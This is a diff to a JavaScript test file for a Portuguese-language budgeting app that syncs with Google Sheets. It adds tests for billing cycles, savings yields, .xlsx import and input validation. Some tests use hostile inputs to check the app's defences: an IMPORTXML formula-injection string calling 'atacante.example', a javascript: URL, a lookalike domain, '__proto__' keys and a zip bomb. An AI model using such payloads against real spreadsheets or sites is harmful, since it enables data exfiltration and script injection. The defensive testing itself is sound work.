@@ -4,6 +4,7 @@ const assert = require('node:assert/strict');
 const fs = require('node:fs');
 const path = require('node:path');
 const vm = require('node:vm');
+const zlib = require('node:zlib');
 
 const RAIZ = path.join(__dirname, '..');
 
@@ -70,13 +71,57 @@ function carregarPagina() {
   const logica = app.split('\n').slice(2).join('\n').replace(/let S = carregar\(\);[\s\S]*$/, '');
   const cripto = app.slice(app.indexOf('const CRIPTO_OK'), app.indexOf('let botaoSenha'));
   assert.ok(logica.includes('function resumo(') && cripto.includes('function decifrar('), 'trechos da página encontrados');
-  const ctx = vm.createContext({ console, Intl, URL, crypto: globalThis.crypto, TextEncoder, TextDecoder, btoa, atob });
+  const ctx = vm.createContext({ console, Intl, URL, crypto: globalThis.crypto, TextEncoder, TextDecoder, btoa, atob, Blob, DecompressionStream });
   vm.runInContext(`var window = this, localStorage; (function(){ ${logica}${cripto}
-    this.pg = { estadoInicial, normalizar, resumo, avancarMes, fgtsMes, projetarFgts, fgtsPorAno, linkGoogle, temDados, resumoDados, cifrar, decifrar, CRIPTO_OK, esc }; }).call(this);`, ctx);
+    this.pg = { estadoInicial, normalizar, resumo, avancarMes, cicloDoBolso, diasDoCiclo, rendimentoPorquinho, lerTaxaBcb, urlBcb, linkPlanilha, lerZip, abasDoXlsx, estadoDaPlanilha, ehPlanilhaDoBolso, fgtsMes, projetarFgts, fgtsPorAno, linkGoogle, temDados, resumoDados, cifrar, decifrar, CRIPTO_OK, esc }; }).call(this);`, ctx);
   return ctx.pg;
 }
 
 const pg = carregarPagina();
+
+function zipar(arquivos) {
+  const locais = [], central = [];
+  let pos = 0;
+  for (const [nome, conteudo, comprimir] of arquivos) {
+    const bruto = Buffer.from(conteudo, 'utf8'), dados = comprimir ? zlib.deflateRawSync(bruto) : bruto, n = Buffer.from(nome, 'utf8');
+    const lh = Buffer.alloc(30);
+    lh.writeUInt32LE(0x04034b50, 0); lh.writeUInt16LE(comprimir ? 8 : 0, 8); lh.writeUInt32LE(dados.length, 18); lh.writeUInt32LE(bruto.length, 22); lh.writeUInt16LE(n.length, 26);
+    const ch = Buffer.alloc(46);
+    ch.writeUInt32LE(0x02014b50, 0); ch.writeUInt16LE(comprimir ? 8 : 0, 10); ch.writeUInt32LE(dados.length, 20); ch.writeUInt32LE(bruto.length, 24); ch.writeUInt16LE(n.length, 28); ch.writeUInt32LE(pos, 42);
+    locais.push(lh, n, dados); central.push(ch, n);
+    pos += 30 + n.length + dados.length;
+  }
+  const cd = Buffer.concat(central), fim = Buffer.alloc(22);
+  fim.writeUInt32LE(0x06054b50, 0); fim.writeUInt16LE(arquivos.length, 8); fim.writeUInt16LE(arquivos.length, 10); fim.writeUInt32LE(cd.length, 12); fim.writeUInt32LE(pos, 16);
+  const b = Buffer.concat([...locais, cd, fim]);
+  return b.buffer.slice(b.byteOffset, b.byteOffset + b.length);
+}
+
+function xlsxDaPlanilha(planilha) {
+  const esc = (v) => String(v).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+  const col = (c) => { let s = ''; for (let n = c; n > 0; n = Math.floor((n - 1) / 26)) s = String.fromCharCode(65 + ((n - 1) % 26)) + s; return s; };
+  const textos = [], idx = new Map(), abas = planilha.getSheets();
+  const folhas = abas.map((aba, i) => {
+    const porLinha = {};
+    for (const [k, v] of Object.entries(aba.cel)) { const [r, c] = k.split(',').map(Number); (porLinha[r] ||= []).push([c, v]); }
+    const linhas = Object.keys(porLinha).map(Number).sort((a, b) => a - b).map((r) => `<row r="${r}">` + porLinha[r].sort((a, b) => a[0] - b[0]).map(([c, v]) => {
+      const ref = col(c) + r;
+      if (v === '' || v == null) return `<c r="${ref}" s="1"/>`;
+      if (typeof v === 'number') return `<c r="${ref}" s="2"><v>${v}</v></c>`;
+      if (aba.nome === 'Config' && c === 3) return `<c r="${ref}" t="inlineStr"><is><t xml:space="preserve">${esc(v)}</t></is></c>`;
+      if (!idx.has(v)) { idx.set(v, textos.length); textos.push(v); }
+      return `<c r="${ref}" t="s"><v>${idx.get(v)}</v></c>`;
+    }).join('') + '</row>').join('');
+    return [`xl/worksheets/sheet${i + 1}.xml`, `<?xml version="1.0"?><worksheet xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"><cols><col min="1" max="1"/></cols><sheetData>${linhas}</sheetData></worksheet>`, i % 2 === 0];
+  });
+  const ss = textos.map((t, i) => i === 0 ? `<si><r><rPr><b/></rPr><t>${esc(t)}</t></r></si>` : `<si><t xml:space="preserve">${esc(t)}</t></si>`).join('');
+  return zipar([
+    ['xl/workbook.xml', `<workbook xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"><sheets>${abas.map((a, i) => `<sheet name="${esc(a.nome)}" sheetId="${i + 1}" r:id="rId${i + 1}"/>`).join('')}</sheets></workbook>`, true],
+    ['xl/_rels/workbook.xml.rels', `<Relationships>${abas.map((a, i) => `<Relationship Id="rId${i + 1}" Type="x" Target="worksheets/sheet${i + 1}.xml"/>`).join('')}</Relationships>`, false],
+    ['xl/sharedStrings.xml', `<sst xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main">${ss}</sst>`, true],
+    ...folhas
+  ]);
+}
 
 function exemplo() {
   return pg.normalizar({
@@ -97,11 +142,11 @@ function exemplo() {
       { id: 'a2', nome: 'Licenciamento', valor: 240, mes: 4, parcelas: 1, reservado: 0 }
     ],
     porquinhos: [
-      { id: 'p1', nome: 'Viagem', meta: 3000, guardado: 600, ate: '2027-12', mensal: 0 },
+      { id: 'p1', nome: 'Viagem', meta: 3000, guardado: 600, ate: '2027-12', mensal: 0, onde: 'Banco Exemplo', aplicacao: 'cdb', taxa: 110 },
       { id: 'p2', nome: 'Reserva', meta: 0, guardado: 0, ate: null, mensal: 150 }
     ],
     besteira: { teto: 300, gastos: [{ id: 'b1', data: '2027-01-05', desc: 'Café', cat: 'lanche', valor: 25, mes: '2027-01' }] },
-    historico: [], quitadas: [],
+    historico: [], quitadas: [], taxas: { cdi: 13.65, ipca: 4.63, cdiEm: '2026-11-27', ipcaEm: '2026-10-01', buscadoEm: '2026-11-30' },
     fgts: { ativo: true, saldo: 10000, bruto: 5000, aliquota: 8, tr: 0.15, decimo: true, ferias: 3 }
   });
 }
@@ -194,6 +239,93 @@ test('fechar o mês desconta parcelas, quita o que acabou e enche os porquinhos'
   assert.deepEqual(Array.from(estado.quitadas, (q) => q.nome), ['Curso']);
 });
 
+test('gasto anual fora do saldo não pesa no mês nem soma ao que já foi separado', () => {
+  const s = exemplo();
+  assert.equal(s.anuais[1].desconta, true);
+  s.anuais[1].desconta = false;
+  assert.equal(pg.resumo(s).anuais, 0);
+  assert.equal(pg.resumo(s).livre, 1510);
+  assert.equal(pg.avancarMes(s, true).estado.anuais[1].reservado, 0);
+  s.anuais[0].desconta = false;
+  s.mesRef = '2027-03';
+  assert.equal(pg.resumo(s).anuais, 0);
+  assert.equal(pg.normalizar({ salario: 1, contas: [], anuais: [{ nome: 'x', desconta: 'não' }] }).anuais[0].desconta, true);
+});
+
+test('mês do Bolso: segue o calendário ou vira no dia em que a fatura fecha', () => {
+  const ciclo = (fech, a, m, d) => { const c = pg.cicloDoBolso(fech, new Date(a, m - 1, d)); return [c.mes, pg.diasDoCiclo(c, new Date(a, m - 1, d)).restantes]; };
+  assert.deepEqual(ciclo(null, 2026, 11, 30), ['2026-11', 1]);
+  assert.deepEqual(ciclo(null, 2026, 11, 1), ['2026-11', 30]);
+  assert.deepEqual(ciclo(4, 2026, 11, 30), ['2026-11', 4]);
+  assert.deepEqual(ciclo(4, 2026, 12, 3), ['2026-11', 1]);
+  assert.deepEqual(ciclo(4, 2026, 12, 4), ['2026-12', 31]);
+  assert.deepEqual(ciclo(4, 2027, 1, 2), ['2026-12', 2]);
+  assert.deepEqual(ciclo(25, 2026, 11, 24), ['2026-11', 1]);
+  assert.deepEqual(ciclo(25, 2026, 11, 25), ['2026-12', 30]);
+  assert.deepEqual(ciclo(31, 2027, 2, 28), ['2027-03', 31]);
+  assert.equal(pg.diasDoCiclo(pg.cicloDoBolso(4, new Date(2026, 10, 30)), new Date(2026, 10, 30)).passados, 26);
+  assert.equal(pg.normalizar({ salario: 1, contas: [], cartao: { fechamento: 4 } }).cartao.fechamento, 4);
+  for (const ruim of [0, 32, -1, '4', null]) assert.equal(pg.normalizar({ salario: 1, contas: [], cartao: { fechamento: ruim } }).cartao.fechamento, null, String(ruim));
+});
+
+test('porquinho: guarda onde está e estima quanto rende em cada aplicação', () => {
+  const s = exemplo(), tx = s.taxas, perto = (a, b) => assert.ok(Math.abs(a - b) < 1e-9, `${a} != ${b}`);
+  const rende = (aplicacao, taxa, guardado = 1000, taxas = tx) => pg.rendimentoPorquinho({ aplicacao, taxa, guardado }, taxas, 0.15);
+  assert.equal(s.porquinhos[0].onde, 'Banco Exemplo');
+  const cdb = rende('cdb', 110);
+  perto(cdb.anual, 1.1 * 0.1365);
+  assert.equal(cdb.mes, 11.73);
+  assert.equal(cdb.isento, false);
+  perto(rende('tesouroPre', 12).anual, 0.12);
+  perto(rende('tesouroIpca', 6).anual, 1.0463 * 1.06 - 1);
+  assert.equal(rende('lci', 95).isento, true);
+  perto(rende('poupanca', null).mensal, 1.005 * 1.0015 - 1);
+  perto(rende('poupanca', null, 1000, { cdi: 7, ipca: null }).mensal, Math.pow(1 + 7.1 * 0.7 / 100, 1 / 12) * 1.0015 - 1);
+  assert.equal(rende('parado', null), null);
+  assert.equal(rende('', 100), null);
+  assert.equal(rende('cdb', 110, 1000, { cdi: null, ipca: null }).falta, 'cdi');
+  assert.equal(rende('tesouroIpca', 6, 1000, { cdi: 13, ipca: null }).falta, 'ipca');
+  assert.equal(rende('cdbPre', null).falta, 'taxa');
+  const n = pg.normalizar({ salario: 1, contas: [], taxas: { cdi: 500, ipca: '4' },
+    porquinhos: [{ onde: `<b>${'x'.repeat(80)}`, aplicacao: '__proto__', taxa: -3 }, { aplicacao: 'toString', taxa: 1e6 }] });
+  assert.equal(n.porquinhos[0].onde.length, 40);
+  assert.equal(n.porquinhos[0].aplicacao, '');
+  assert.equal(n.porquinhos[0].taxa, null);
+  assert.equal(n.porquinhos[1].aplicacao, '');
+  assert.equal(n.porquinhos[1].taxa, null);
+  assert.deepEqual({ ...n.taxas }, { cdi: null, ipca: null, cdiEm: '', ipcaEm: '', buscadoEm: '' });
+});
+
+test('taxas do Banco Central: só aceita a resposta no formato da série', () => {
+  assert.equal(pg.urlBcb(4389), 'https://api.bcb.gov.br/dados/serie/bcdata.sgs.4389/dados/ultimos/1?formato=json');
+  assert.deepEqual({ ...pg.lerTaxaBcb([{ data: '27/11/2026', valor: '13.65' }]) }, { valor: 13.65, data: '2026-11-27' });
+  assert.deepEqual({ ...pg.lerTaxaBcb([{ data: '01/10/2026', valor: '4.63' }]) }, { valor: 4.63, data: '2026-10-01' });
+  for (const ruim of [null, {}, [], [{}], [{ data: '27/11/2026', valor: 13.65 }], [{ data: '2026-11-27', valor: '13.65' }],
+    [{ data: '27/11/2026', valor: '<b>1</b>' }], [{ data: '27/11/2026', valor: '0' }], [{ data: '27/11/2026', valor: '150' }],
+    [{ data: '27/11/2026', valor: '1e3' }], [{ data: '27/11/2026', valor: '13.65' }, { data: '28/11/2026', valor: '13.65' }]]) {
+    assert.equal(pg.lerTaxaBcb(ruim), null, JSON.stringify(ruim));
+  }
+  const n = pg.normalizar({ salario: 1, contas: [], taxas: { cdi: 13.65, cdiEm: '27/11/2026', ipcaEm: '<x>', buscadoEm: '2026-11-30' } });
+  assert.deepEqual({ ...n.taxas }, { cdi: 13.65, ipca: null, cdiEm: '', ipcaEm: '', buscadoEm: '2026-11-30' });
+});
+
+test('fechar o mês pode somar o rendimento estimado de cada porquinho', () => {
+  const sem = pg.avancarMes(exemplo(), true);
+  assert.equal(sem.estado.porquinhos[0].guardado, 800);
+  assert.equal(sem.rendeu, 0);
+  const com = pg.avancarMes(exemplo(), true, true);
+  assert.equal(com.rendeu, 7.04);
+  assert.equal(com.estado.porquinhos[0].guardado, 807.04);
+  assert.equal(com.estado.porquinhos[1].guardado, 150);
+  const s = exemplo();
+  s.porquinhos[0].guardado = 2995;
+  s.porquinhos[0].mensal = 1;
+  const meta = pg.avancarMes(s, false, true);
+  assert.ok(meta.eventos.some((e) => e.tipo === 'meta' && e.nome === 'Viagem'));
+  s.taxas.cdi = null;
+  assert.equal(pg.avancarMes(s, true, true).rendeu, 0);
+});
+
 test('nome do perfil perde espaços e caracteres de controle', () => {
   assert.equal(pg.normalizar({ salario: 1, contas: [], perfil: { nome: '  <b>Ana</b>\u0000 ' } }).perfil.nome, '<b>Ana</b>');
 });
@@ -261,6 +393,15 @@ test('onde salvar: resumo mostra o que existe antes de substituir', () => {
   assert.equal(pg.resumoDados(exemplo()), 'salário de R$ 4.000,00, 4 contas, 2 compras no cartão, 2 porquinhos, mês de janeiro de 2027');
 });
 
+test('link da planilha: só aceita o endereço do Google Sheets', () => {
+  const ok = 'https://docs.google.com/spreadsheets/d/1DZuyVQ-GgzXbhDxrhgbEHkzo8X0HGytNuooir8iDAq8/edit';
+  assert.equal(pg.linkPlanilha(ok), ok);
+  for (const ruim of [['java', 'script:alert(1)'].join(''), 'https://docs.google.com.golpe.com/spreadsheets/d/1DZuyVQ-GgzXbhDxrhgbEHkzo8X0HGytNuooir8iDAq8',
+    'http://docs.google.com/spreadsheets/d/1DZuyVQ-GgzXbhDxrhgbEHkzo8X0HGytNuooir8iDAq8', 'https://docs.google.com/spreadsheets/d/curto', '"><img>', null]) {
+    assert.equal(pg.linkPlanilha(ruim), '', String(ruim));
+  }
+});
+
 test('textos livres são escapados antes de ir para a tela', () => {
   assert.equal(pg.esc('<b>"x"&\''), '&lt;b&gt;&quot;x&quot;&amp;&#39;');
 });
@@ -271,7 +412,7 @@ test('backup com senha: abre com a senha certa e recusa o resto', async () => {
   const arq = await pg.cifrar(json, 'senha-forte-123');
   const o = JSON.parse(arq);
   assert.equal(o.formato, 'bolso-em-dia-cifrado');
-  assert.equal(o.iter, 310000);
+  assert.equal(o.iter, 600000);
   assert.ok(!arq.includes('Aluguel') && !arq.includes('4000'));
   assert.equal(await pg.decifrar(o, 'senha-forte-123'), json);
   await assert.rejects(pg.decifrar(o, 'senha-errada'));
@@ -295,6 +436,59 @@ test('servidor: cria as abas, devolve os mesmos dados e detecta conflito', () =>
   assert.equal(srv.salvarDados(JSON.stringify(dados), 0).conflito, true);
 });
 
+test('servidor: guarda se o gasto anual desconta do saldo e completa a coluna em planilha antiga', () => {
+  const planilha = criarPlanilha();
+  const srv = carregarServidor(planilha);
+  const dados = exemplo();
+  dados.anuais[1].desconta = false;
+  dados.cartao.fechamento = 4;
+  srv.salvarDados(JSON.stringify(dados), 0);
+  assert.deepEqual(Array.from(srv.carregarDados().estado.anuais, (a) => a.desconta), [true, false]);
+  assert.equal(srv.carregarDados().estado.cartao.fechamento, 4);
+  const aba = planilha.getSheetByName('Anuais');
+  assert.equal(aba.getRange(1, 7).getValue(), 'Desconta do saldo do mês (sim ou não)');
+  for (const k of Object.keys(aba.cel)) if (k.endsWith(',7')) delete aba.cel[k];
+  assert.deepEqual(Array.from(srv.carregarDados().estado.anuais, (a) => a.desconta), [true, true]);
+  aba.cel['3,7'] = 'Nao';
+  assert.equal(srv.carregarDados().estado.anuais[1].desconta, false);
+  srv.salvarDados(JSON.stringify(dados), 1);
+  assert.equal(aba.getRange(1, 7).getValue(), 'Desconta do saldo do mês (sim ou não)');
+  assert.equal(aba.getRange(1, 6).getValue(), 'Já separado (só à vista)');
+});
+
+test('importar: a planilha baixada do Google em .xlsx volta com os mesmos dados', async () => {
+  const planilha = criarPlanilha();
+  const srv = carregarServidor(planilha);
+  const dados = exemplo();
+  dados.contas[0].nome = 'Café & <pão> "da" esquina';
+  dados.contas[1].nome = '=1+1';
+  dados.anuais[1].desconta = false;
+  dados.cartao.fechamento = 4;
+  srv.salvarDados(JSON.stringify(dados), 0);
+  const abas = await pg.abasDoXlsx(xlsxDaPlanilha(planilha));
+  assert.ok(pg.ehPlanilhaDoBolso(abas));
+  assert.equal(JSON.stringify(pg.normalizar(pg.estadoDaPlanilha(abas))), JSON.stringify(pg.normalizar(dados)));
+  assert.equal(pg.ehPlanilhaDoBolso({ Planilha1: [['a']] }), false);
+  const proto = await pg.abasDoXlsx(zipar([['xl/workbook.xml', '<workbook><sheets><sheet name="__proto__" r:id="rId1"/></sheets></workbook>', true],
+    ['xl/_rels/workbook.xml.rels', '<Relationships><Relationship Id="rId1" Target="worksheets/sheet1.xml"/></Relationships>', false],
+    ['xl/worksheets/sheet1.xml', '<worksheet><sheetData><row r="1"><c r="A1" t="inlineStr"><is><t>Chave</t></is></c></row></sheetData></worksheet>', true]]));
+  assert.equal(Object.getPrototypeOf(proto), null);
+  assert.equal(pg.ehPlanilhaDoBolso(proto), false);
+  await assert.rejects(pg.abasDoXlsx(new ArrayBuffer(10)));
+  await assert.rejects(pg.abasDoXlsx(zipar([['outro.txt', 'oi', true]])));
+  const bomba = zipar([['xl/workbook.xml', 'x'.repeat(11 * 1024 * 1024), true]]);
+  await assert.rejects(pg.abasDoXlsx(bomba), /grande demais/);
+});
+
+test('importar: datas que o Sheets virou número voltam para AAAA-MM', () => {
+  const s = pg.estadoDaPlanilha({ Config: [['Chave', 'Valor'], ['mesRef', 46357], ['salario', '4.000,00']], Contas: [['ID']],
+    Porquinhos: [['ID'], ['p1', 'Viagem', 3000, 600, 46722, '', '', 'Banco', 'CDB pós-fixado', 110]] });
+  assert.equal(s.mesRef, '2026-12');
+  assert.equal(s.salario, 4000);
+  assert.equal(s.porquinhos[0].ate, '2027-12');
+  assert.equal(s.porquinhos[0].aplicacao, 'cdb');
+});
+
 test('servidor: texto que começa com = + - @ nunca vira fórmula', () => {
   const srv = carregarServidor(criarPlanilha());
   const dados = exemplo();
@@ -303,9 +497,11 @@ test('servidor: texto que começa com = + - @ nunca vira fórmula', () => {
   dados.contas[1].nome = '+5';
   dados.contas[2].nome = '@x';
   dados.contas[3].nome = '-1';
+  dados.cartao.itens[0].nome = '\uFEFF=IMPORTXML("http://atacante.example","//a")';
   srv.salvarDados(JSON.stringify(dados), 1);
   const lido = srv.carregarDados().estado.contas;
   assert.deepEqual(Array.from(lido, (c) => c.nome), Array.from(dados.contas, (c) => c.nome));
+  assert.equal(srv.carregarDados().estado.cartao.itens[0].nome, '=IMPORTXML("http://atacante.example","//a")');
 });
 
 test('servidor: recusa envio grande demais ou fora do formato', () => {
